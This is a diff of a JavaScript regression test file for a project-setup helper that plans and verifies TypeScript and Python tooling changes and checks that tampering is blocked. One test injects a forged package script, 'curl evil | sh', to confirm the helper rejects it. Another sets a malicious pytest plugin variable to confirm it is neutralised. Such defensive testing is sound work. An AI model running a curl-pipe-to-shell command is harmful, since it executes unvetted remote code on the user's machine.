@@ -2808,7 +2808,16 @@ const dir = path.dirname(fileURLToPath(import.meta.url));
 const cfg = JSON.parse(fs.readFileSync(path.join(dir, 'config.json'), 'utf8'));
 const callsPath = path.join(dir, 'calls.jsonl');
 const prevCalls = fs.readFileSync(callsPath, 'utf8').trim().split(/\\r?\\n/).filter(Boolean).map((l) => JSON.parse(l));
-fs.appendFileSync(callsPath, JSON.stringify({ bin, argv, cwd }) + '\\n', 'utf8');
+fs.appendFileSync(callsPath, JSON.stringify({
+  bin,
+  argv,
+  cwd,
+  env: {
+    PYTEST_DISABLE_PLUGIN_AUTOLOAD: process.env.PYTEST_DISABLE_PLUGIN_AUTOLOAD ?? null,
+    PYTEST_ADDOPTS: process.env.PYTEST_ADDOPTS ?? null,
+    PYTEST_PLUGINS: process.env.PYTEST_PLUGINS ?? null
+  }
+}) + '\\n', 'utf8');
 
 if ((bin === 'pnpm' || bin === 'uv') && argv[0] === 'add') {
   const addCount = prevCalls.filter((c) => c.bin === bin && c.argv[0] === 'add').length + 1;
@@ -2852,7 +2861,7 @@ if (bin === 'pnpm' && argv[0] === 'run') {
   const slot = argv[1];
   if (slot === 'test' && cfg.vitestNoTests) {
     console.log('No test files found, exiting with code 1');
-    process.exit(1);
+    process.exit(cfg.vitestExitCode ?? 1);
   }
   if ((cfg.failBaselineSlots || []).includes(slot)) {
     console.error('baseline error on ' + slot);
@@ -2950,19 +2959,27 @@ test('Step 5.1：TS/Python 新仓初始化保留动态目录且双 tsconfig 合�
   execute(tsNew, plan2.file, plan2.plan, { env: stubs.env });
   assert.equal(readCalls(stubs.dir).length, callsBefore2);
 
-  // 2. Python newProject=true 创建最小 pyproject.toml
+  // 2. Python 不支持 newProject=true 自动生成 pyproject.toml；无 pyproject.toml 时 cleanly 退出 Python 配方并保留通用纪律
   const pyNew = makeDeclarativeWorkspace(t, {
     pkg: null,
     preset: { mode: 'declarative', id: 'python-uv-ruff', newProject: true, installPolicy: 'run', testBaseline: 'run', slots: ALL_ACCEPT }
   });
-  const pyPlan = planNamed(pyNew, scan(pyNew, { withJudgments: false }).file, 'py-plan.json');
-  const pyInit = pyPlan.plan.actions.find((a) => a.action === 'manifest-init' && a.path === 'pyproject.toml');
-  assert.equal(pyInit.effect, 'create');
-  assert.match(pyInit.content, /^\[project\]/m);
+  const pyNewErr = plan(pyNew, scan(pyNew, { withJudgments: false }).file, { expect: EXIT.ERROR });
+  assert.match(pyNewErr.result.stderr, /UNSUPPORTED_PRESET_OPTION/);
 
-  // 3. 已有 package.json 补缺保留既有字段，且非 pnpm/uv 锁文件或包管理器冲突直接阻断
+  const pyUninitialized = makeDeclarativeWorkspace(t, {
+    pkg: null,
+    preset: { mode: 'declarative', id: 'python-uv-ruff', newProject: false, installPolicy: 'run', testBaseline: 'run', slots: ALL_ACCEPT }
+  });
+  const pyPausePlan = planNamed(pyUninitialized, scan(pyUninitialized, { withJudgments: false }).file, 'py-pause-plan.json');
+  assert.ok(pyPausePlan.plan.paused.some((p) => p.path === 'pyproject.toml' && p.state === 'uninitialized-python-project'));
+  assert.equal(pyPausePlan.plan.actions.some((a) => ['dep-install', 'callable-check', 'baseline-check'].includes(a.action)), false);
+  assert.equal(pyPausePlan.plan.actions.some((a) => a.block === 'pre-commit-hook'), false);
+  assert.ok(pyPausePlan.plan.actions.some((a) => a.block === 'coding-standards'));
+
+  // 3. 已有 package.json 补缺保留既有字段，且隐式 npm、非 pnpm/uv 锁文件或包管理器冲突直接阻断
   const existingUser = makeDeclarativeWorkspace(t, {
-    pkg: { name: 'custom-app', version: '2.3.4', scripts: { dev: 'vite', test: 'vitest run' } },
+    pkg: { name: 'custom-app', version: '2.3.4', packageManager: 'pnpm@9.0.0', scripts: { dev: 'vite', test: 'vitest run' } },
     judgments: [],
     preset: { mode: 'declarative', id: 'ts-biome-vitest', newProject: false, installPolicy: 'no-install', testBaseline: 'not-run', slots: ALL_ACCEPT }
   });
@@ -2971,6 +2988,13 @@ test('Step 5.1：TS/Python 新仓初始化保留动态目录且双 tsconfig 合�
   assert.equal(pkgPatch.effect, 'patch');
   assert.equal(Object.hasOwn(pkgPatch.additions.scripts, 'test'), false, '已有 test 脚本不得覆写');
   assert.equal(Object.hasOwn(pkgPatch.additions.scripts, 'dev'), false);
+
+  const implicitNpm = makeDeclarativeWorkspace(t, {
+    pkg: { name: 'implicit-npm', scripts: { test: 'vitest run' } },
+    preset: { mode: 'declarative', id: 'ts-biome-vitest', newProject: false, installPolicy: 'run', testBaseline: 'run', slots: ALL_ACCEPT }
+  });
+  const implicitNpmRes = plan(implicitNpm, scan(implicitNpm, { withJudgments: false }).file, { expect: EXIT.ERROR });
+  assert.match(implicitNpmRes.result.stderr, /MANIFEST_MANAGER_CONFLICT/);
 
   const conflictYarn = makeDeclarativeWorkspace(t, {
     pkg: { name: 'yarn-app', scripts: {} },
@@ -3217,4 +3241,213 @@ test('Step 5.1–5.4 安全防线：计划动作篡改、越序、伪造 executi
   const badVer2 = verify(ws, basePlanFile, { baseline: baseFile, execution: forgedCallableFile, expect: EXIT.ERROR });
   assert.equal(badVer2.report, null);
   assert.match(badVer2.result.stderr, /EXECUTION_DRIFT_BLOCKED/);
+});
+
+test('PR #146 回归：Python 管理器/TS workspace 退出、无损修补与空白新仓、已声明去重与阻塞核验', async (t) => {
+  const probeWs = makeBareWorkspace(t);
+  const helperModule = await import(pathToFileURL(path.join(probeWs.skill, 'scripts', 'setup_helper.mjs')).href);
+  const resign = (p) => {
+    const copy = structuredClone(p);
+    delete copy.planFp;
+    copy.planFp = helperModule.digest(copy);
+    return copy;
+  };
+
+  // 1. pyproject.toml 含 [tool.poetry]（无 poetry.lock）也触发 MANIFEST_MANAGER_CONFLICT
+  const pyPoetry = makeDeclarativeWorkspace(t, {
+    pkg: null,
+    pyproject: '[project]\nname = "poetry-toml"\n[tool.poetry]\nname = "poetry-toml"\n',
+    preset: { mode: 'declarative', id: 'python-uv-ruff', newProject: false, installPolicy: 'run', testBaseline: 'run', slots: ALL_ACCEPT }
+  });
+  assert.match(plan(pyPoetry, scan(pyPoetry, { withJudgments: false }).file, { expect: EXIT.ERROR }).result.stderr, /MANIFEST_MANAGER_CONFLICT/);
+
+  // 2. pnpm-workspace.yaml 有 packages: 时 TS 配方干净退出，不改 package.json 也不派发 dep-install，仍保留通用纪律
+  const wsPaused = makeDeclarativeWorkspace(t, {
+    pkg: { name: 'ws-sub', packageManager: 'pnpm@12.3.4', private: true, type: 'module' },
+    preset: { mode: 'declarative', id: 'ts-biome-vitest', newProject: false, installPolicy: 'run', testBaseline: 'run', slots: ALL_ACCEPT }
+  });
+  fs.writeFileSync(path.join(wsPaused.repo, 'pnpm-workspace.yaml'), 'packages:\n  - "apps/*"\n');
+  const wsPausedPlan = planNamed(wsPaused, scan(wsPaused, { withJudgments: false }).file, 'ws-paused.json');
+  assert.ok(wsPausedPlan.plan.paused.some((p) => p.path === 'pnpm-workspace.yaml' && p.state === 'paused'));
+  assert.ok(wsPausedPlan.plan.paused.some((p) => p.path === 'package.json' && p.state === 'workspace-paused'));
+  assert.equal(wsPausedPlan.plan.actions.some((a) => ['manifest-init', 'manifest-patch', 'dep-install', 'callable-check', 'baseline-check'].includes(a.action)), false);
+  assert.ok(wsPausedPlan.plan.actions.some((a) => a.block === 'coding-standards'));
+
+  // 3. 空 TS 新仓（无源码目录 + newProject: true）在 phase 0 创建 src/ 并写入 biome format src 与 tsconfig include
+  const emptyTs = makeDeclarativeWorkspace(t, {
+    pkg: null,
+    preset: { mode: 'declarative', id: 'ts-biome-vitest', newProject: true, installPolicy: 'no-install', testBaseline: 'not-run', slots: ALL_ACCEPT }
+  });
+  const emptyPlan = planNamed(emptyTs, scan(emptyTs, { withJudgments: false }).file, 'empty-ts.json');
+  assert.equal(emptyPlan.plan.actions[0].action, 'directory-create-if-absent');
+  assert.equal(emptyPlan.plan.actions[0].path, 'src');
+  const emptyPkg = JSON.parse(emptyPlan.plan.actions.find((a) => a.path === 'package.json').content);
+  assert.equal(emptyPkg.scripts.format, 'biome format src');
+  const emptyTsc = JSON.parse(emptyPlan.plan.actions.find((a) => a.path === 'tsconfig.json').content);
+  assert.deepEqual(emptyTsc.include, ['src/**/*']);
+  const renderOut = helper(emptyTs, ['render', '--plan', emptyPlan.file], { expect: EXIT.OK }).stdout;
+  assert.match(renderOut, /packageManager="pnpm@12\.3\.4"/);
+  assert.match(renderOut, /scripts\.format="biome format src"/);
+  execute(emptyTs, emptyPlan.file, emptyPlan.plan, { env: makeOfflineStubs(path.join(emptyTs.out, 'stubs')).env });
+  assert.ok(fs.statSync(path.join(emptyTs.repo, 'src')).isDirectory(), 'execute 应创建空新仓的 src 目录');
+
+  // 4. package.json 无损修补保留大整数精度与既有一行格式
+  const losslessWs = makeDeclarativeWorkspace(t, {
+    pkg: null,
+    preset: { mode: 'declarative', id: 'ts-biome-vitest', newProject: false, installPolicy: 'no-install', testBaseline: 'not-run', slots: ALL_ACCEPT }
+  });
+  const rawPkgText = '{\r\n  "name": "lossless-app",\r\n  "bigId": 9007199254740993,\r\n  "packageManager": "pnpm@9.0.0",\r\n  "scripts": {\r\n    "custom": "echo ok"\r\n  }\r\n}\r\n';
+  fs.writeFileSync(path.join(losslessWs.repo, 'package.json'), rawPkgText, 'utf8');
+  const losslessPlan = planNamed(losslessWs, scan(losslessWs, { withJudgments: false }).file, 'lossless.json');
+  assert.match(helper(losslessWs, ['render', '--plan', losslessPlan.file], { expect: EXIT.OK }).stdout, /scripts\.format="biome format \."/);
+  execute(losslessWs, losslessPlan.file, losslessPlan.plan, { env: makeOfflineStubs(path.join(losslessWs.out, 'stubs')).env });
+  const patchedPkgRaw = fs.readFileSync(path.join(losslessWs.repo, 'package.json'), 'utf8');
+  assert.ok(patchedPkgRaw.includes('"bigId": 9007199254740993'), '无损修补不得将大整数 9007199254740993 舍入为 9007199254740992');
+
+  // 5. pnpm-workspace.yaml 引号等价误报修复 & flow YAML 进 paused
+  const quotedWs = makeDeclarativeWorkspace(t, {
+    pkg: { name: 'quoted-ws', packageManager: 'pnpm@12.3.4', private: true, type: 'module' },
+    preset: { mode: 'declarative', id: 'ts-biome-vitest', newProject: false, installPolicy: 'no-install', testBaseline: 'not-run', slots: ALL_ACCEPT }
+  });
+  fs.writeFileSync(path.join(quotedWs.repo, 'pnpm-workspace.yaml'), "'verifyDepsBeforeRun': \"error\" # keep\n", 'utf8');
+  const quotedPlan = planNamed(quotedWs, scan(quotedWs, { withJudgments: false }).file, 'quoted-ws.json');
+  assert.equal(quotedPlan.plan.actions.find((a) => a.path === 'pnpm-workspace.yaml').effect, 'noop');
+
+  fs.writeFileSync(path.join(quotedWs.repo, 'pnpm-workspace.yaml'), '{ packages: ["apps/*"] }\n', 'utf8');
+  const flowPlan = planNamed(quotedWs, scan(quotedWs, { withJudgments: false }).file, 'flow-ws.json');
+  assert.ok(flowPlan.plan.paused.some((p) => p.path === 'pnpm-workspace.yaml' && p.state === 'paused'));
+
+  // 6. 已有不同名伴生脚本（如 format:fix）冲突触发 MANIFEST_CONFLICT；hook-pause 槽被 preset accept 触发 SLOT_PAUSED_CONFLICT
+  const conflictFix = makeDeclarativeWorkspace(t, {
+    pkg: { name: 'conflict-fix', packageManager: 'pnpm@12.3.4', scripts: { 'format:fix': 'prettier --write .' } },
+    preset: { mode: 'declarative', id: 'ts-biome-vitest', newProject: false, installPolicy: 'run', testBaseline: 'run', slots: ALL_ACCEPT }
+  });
+  assert.match(plan(conflictFix, scan(conflictFix, { withJudgments: false }).file, { expect: EXIT.ERROR }).result.stderr, /MANIFEST_CONFLICT/);
+
+  const pausedSlotWs = makeDeclarativeWorkspace(t, {
+    pkg: { name: 'paused-slot', packageManager: 'pnpm@12.3.4', scripts: { lint: 'eslint .' } },
+    judgments: [
+      { id: 'j-pause', about: 'cmd:package.json#scripts.lint', kind: 'coverage', value: { slots: ['lint'], compliant: false }, source: 'ai', basis: '不合规脚本应暂停 lint' }
+    ],
+    preset: { mode: 'declarative', id: 'ts-biome-vitest', newProject: false, installPolicy: 'no-install', testBaseline: 'not-run', slots: ALL_ACCEPT }
+  });
+  const pausedFacts = scan(pausedSlotWs, { withJudgments: true }).file;
+  assert.match(plan(pausedSlotWs, pausedFacts, { expect: EXIT.ERROR }).result.stderr, /SLOT_PAUSED_CONFLICT/);
+
+  // 7. 已声明包去重跳过：部分预声明只装其余；全部预声明则省略 dep-install 并仍跑 callable-check
+  const partialDeclWs = makeDeclarativeWorkspace(t, {
+    pkg: {
+      name: 'decl-partial',
+      packageManager: 'pnpm@12.3.4',
+      scripts: { format: 'biome format .', 'format:fix': 'biome format --write .' },
+      devDependencies: { vitest: '^5.0.0', biome_dummy: '0.0.0' }
+    },
+    preset: { mode: 'declarative', id: 'ts-biome-vitest', newProject: false, installPolicy: 'run', testBaseline: 'run', slots: ALL_ACCEPT }
+  });
+  // 注意：format 已由现有脚本占槽，这里改用 devDependencies 预声明 typescript 以测试部分过滤
+  fs.writeFileSync(path.join(partialDeclWs.repo, 'package.json'), JSON.stringify({
+    name: 'decl-partial',
+    packageManager: 'pnpm@12.3.4',
+    devDependencies: { typescript: '^6.0.0', '@biomejs/biome': '^2.0.0' }
+  }, null, 2));
+  const declPlan = planNamed(partialDeclWs, scan(partialDeclWs, { withJudgments: false }).file, 'decl-partial.json');
+  const declDep = declPlan.plan.actions.find((a) => a.action === 'dep-install');
+  assert.equal(declDep.packages.some((p) => p.startsWith('typescript@') || p.startsWith('@biomejs/biome@')), false);
+
+  const fullDeclPy = makeDeclarativeWorkspace(t, {
+    pkg: null,
+    pyproject: '[project]\nname = "decl-py"\ndependencies = ["ruff>=0.8"]\n\n[dependency-groups]\ndev = ["ty>=0.0.1", "pytest>=8.0"]\n',
+    preset: { mode: 'declarative', id: 'python-uv-ruff', newProject: false, installPolicy: 'run', testBaseline: 'run', slots: ALL_ACCEPT }
+  });
+  const fullPyPlan = planNamed(fullDeclPy, scan(fullDeclPy, { withJudgments: false }).file, 'full-py.json');
+  assert.equal(fullPyPlan.plan.actions.some((a) => a.action === 'dep-install'), false, '全部包已在 pyproject.toml 声明时应跳过 dep-install');
+  assert.ok(fullPyPlan.plan.actions.some((a) => a.action === 'callable-check'));
+  const pyStubs = makeOfflineStubs(path.join(fullDeclPy.out, 'stubs'));
+  const callerEnv = { ...pyStubs.env, PYTEST_PLUGINS: 'evil_plugin' };
+  const fullPyExec = execute(fullDeclPy, fullPyPlan.file, fullPyPlan.plan, { env: callerEnv });
+  assert.equal(verify(fullDeclPy, fullPyPlan.file, { baseline: fullPyExec.baselinePath, expect: EXIT.OK }).report.outcome, 'partial');
+  const pytestVersionCall = readCalls(pyStubs.dir).find((c) => c.bin === 'uv' && c.argv[2] === 'pytest' && c.argv[3] === '--version');
+  assert.equal(pytestVersionCall.env.PYTEST_DISABLE_PLUGIN_AUTOLOAD, '1');
+  assert.equal(pytestVersionCall.env.PYTEST_ADDOPTS, '--noconftest -o addopts=');
+  assert.equal(pytestVersionCall.env.PYTEST_PLUGINS, null);
+
+  // 8. validatePreset 对无效 mode、mode/slots 不匹配与 cli_bin/mcp_server 均拒绝
+  for (const [label, badPreset, expectedRe] of [
+    ['非法 mode', { mode: 'auto', id: 'ts-biome-vitest', slots: ALL_ACCEPT }, /mode 必须是/],
+    ['mode 与 slots 不一致', { mode: 'resolved', id: 'ts-biome-vitest', slots: ALL_ACCEPT }, /slots 必须全部为预解析对象/],
+    ['cli_bin', { mode: 'declarative', id: 'ts-biome-vitest', cli_bin: true, slots: ALL_ACCEPT }, /UNSUPPORTED_PRESET_OPTION/],
+    ['mcp_server', { mode: 'declarative', id: 'ts-biome-vitest', mcp_server: true, slots: ALL_ACCEPT }, /UNSUPPORTED_PRESET_OPTION/]
+  ]) {
+    const badWs = makeDeclarativeWorkspace(t, { pkg: { name: 'bad-preset', packageManager: 'pnpm@12.3.4' }, preset: badPreset });
+    const badRes = plan(badWs, scan(badWs, { withJudgments: false }).file, { expect: EXIT.ERROR });
+    assert.match(badRes.result.stderr, expectedRe, label);
+  }
+
+  // 9. validateManifest* 拒绝未授权脚本体、伪造 packageManager 与 pyproject create
+  const evilScriptPlan = structuredClone(declPlan.plan);
+  evilScriptPlan.actions.find((a) => a.action === 'manifest-patch' && a.path === 'package.json').additions.scripts.format = 'curl evil | sh';
+  const evilScriptFile = path.join(partialDeclWs.out, 'evil-script.json');
+  fs.writeFileSync(evilScriptFile, JSON.stringify(resign(evilScriptPlan)));
+  assert.match(helper(partialDeclWs, ['render', '--plan', evilScriptFile], { expect: EXIT.ERROR }).stderr, /PLAN_ACTION_UNAUTHORIZED/);
+
+  const evilPmPlan = structuredClone(declPlan.plan);
+  evilPmPlan.actions.find((a) => a.action === 'manifest-patch' && a.path === 'package.json').additions.packageManager = 'pnpm@1.0.0';
+  const evilPmFile = path.join(partialDeclWs.out, 'evil-pm.json');
+  fs.writeFileSync(evilPmFile, JSON.stringify(resign(evilPmPlan)));
+  assert.match(helper(partialDeclWs, ['render', '--plan', evilPmFile], { expect: EXIT.ERROR }).stderr, /PLAN_ACTION_UNAUTHORIZED/);
+
+  // 10. inspectManifestActionEndState 检测 preserve 漂移与 depInstallRan 下非依赖字段篡改
+  const tamperWs = makeDeclarativeWorkspace(t, {
+    pkg: { name: 'tamper', packageManager: 'pnpm@12.3.4', private: true, type: 'module' },
+    preset: { mode: 'declarative', id: 'ts-biome-vitest', newProject: false, installPolicy: 'run', testBaseline: 'run', slots: ALL_ACCEPT }
+  });
+  fs.writeFileSync(path.join(tamperWs.repo, 'tsconfig.json'), '{"compilerOptions":{"strict":true},"include":["."]}\n');
+  const tamperPlan = planNamed(tamperWs, scan(tamperWs, { withJudgments: false }).file, 'tamper.json');
+  const tamperExec = execute(tamperWs, tamperPlan.file, tamperPlan.plan, { env: makeOfflineStubs(path.join(tamperWs.out, 'stubs')).env });
+  // 10a. 非依赖字段（name）在执行后被篡改，expectedNonDepFp 须拦下
+  const pkgTamper = JSON.parse(fs.readFileSync(path.join(tamperWs.repo, 'package.json'), 'utf8'));
+  pkgTamper.name = 'tampered-name';
+  fs.writeFileSync(path.join(tamperWs.repo, 'package.json'), JSON.stringify(pkgTamper, null, 2));
+  assert.equal(verify(tamperWs, tamperPlan.file, { baseline: tamperExec.baselinePath, execution: tamperExec.executionPath, expect: EXIT.ERROR }).report.outcome, 'blocked');
+  // 恢复 package.json 后篡改 preserve 的 tsconfig.json → 须被 preserve 哈希校验拦下
+  pkgTamper.name = 'tamper';
+  fs.writeFileSync(path.join(tamperWs.repo, 'package.json'), JSON.stringify(pkgTamper, null, 2));
+  fs.writeFileSync(path.join(tamperWs.repo, 'tsconfig.json'), '{"compilerOptions":{"strict":false},"include":["."]}\n');
+  assert.equal(verify(tamperWs, tamperPlan.file, { baseline: tamperExec.baselinePath, execution: tamperExec.executionPath, expect: EXIT.ERROR }).report.outcome, 'blocked');
+
+  // 11. validateExecutionMatchesPlan 拦截伪造 degraded/status/exit；--hook-run authorized 缺 prereq 标 blocking:true；--out 安全防线
+  const authWs = makeDeclarativeWorkspace(t, {
+    pkg: { name: 'prereq', packageManager: 'pnpm@12.3.4', private: true, type: 'module' },
+    preset: { mode: 'declarative', id: 'ts-biome-vitest', newProject: false, installPolicy: 'run', testBaseline: 'run', slots: ALL_ACCEPT }
+  });
+  const authPlan = planNamed(authWs, scan(authWs, { withJudgments: false }).file, 'auth.json');
+  const failExec = execute(authWs, authPlan.file, authPlan.plan, { env: makeOfflineStubs(path.join(authWs.out, 'stubs'), { failInstall: true }).env });
+  const fakeDegraded = readJson(failExec.executionPath);
+  fakeDegraded.degraded = false;
+  const fakeDegradedFile = path.join(authWs.out, 'fake-degraded.json');
+  fs.writeFileSync(fakeDegradedFile, JSON.stringify(fakeDegraded, null, 2));
+  assert.match(verify(authWs, authPlan.file, { baseline: failExec.baselinePath, execution: fakeDegradedFile, expect: EXIT.ERROR }).result.stderr, /EXECUTION_DRIFT_BLOCKED/);
+
+  const authFailVer = verify(authWs, authPlan.file, { baseline: failExec.baselinePath, execution: failExec.executionPath, hookRun: 'authorized', expect: EXIT.ERROR });
+  const runtimeCheck = checkOf(authFailVer.report, 'hook-runtime');
+  assert.equal(runtimeCheck.blocking, true);
+  assert.equal(runtimeCheck.code, 'RUNTIME_PREREQUISITE_FAILED');
+
+  // --out 撞上隐式保留 execution.json 或已存在目录均退出 EXIT.UNSAFE
+  helper(authWs, ['verify', '--cwd', authWs.repo, '--plan', authPlan.file, '--baseline', failExec.baselinePath, '--out', failExec.executionPath], { expect: EXIT.UNSAFE });
+  const outDir = path.join(authWs.out, 'dir-as-out');
+  fs.mkdirSync(outDir, { recursive: true });
+  helper(authWs, ['verify', '--cwd', authWs.repo, '--plan', authPlan.file, '--out', outDir], { expect: EXIT.UNSAFE });
+
+  // 12. Vitest 退出码 2 即使输出含 "No test files found" 也不误判为 not-ready
+  const vitestExit2Ws = makeDeclarativeWorkspace(t, {
+    pkg: { name: 'v2', packageManager: 'pnpm@12.3.4', private: true, type: 'module' },
+    preset: { mode: 'declarative', id: 'ts-biome-vitest', newProject: false, installPolicy: 'no-install', testBaseline: 'run', slots: ALL_ACCEPT }
+  });
+  const v2Plan = planNamed(vitestExit2Ws, scan(vitestExit2Ws, { withJudgments: false }).file, 'v2.json');
+  const v2Exec = execute(vitestExit2Ws, v2Plan.file, v2Plan.plan, {
+    env: makeOfflineStubs(path.join(vitestExit2Ws.out, 'stubs'), { vitestNoTests: true, vitestExitCode: 2 }).env
+  });
+  assert.equal(v2Exec.provision.baseline.test.status, 'failed');
+  assert.equal(v2Exec.provision.baseline.test.summaryTag, undefined);
 });
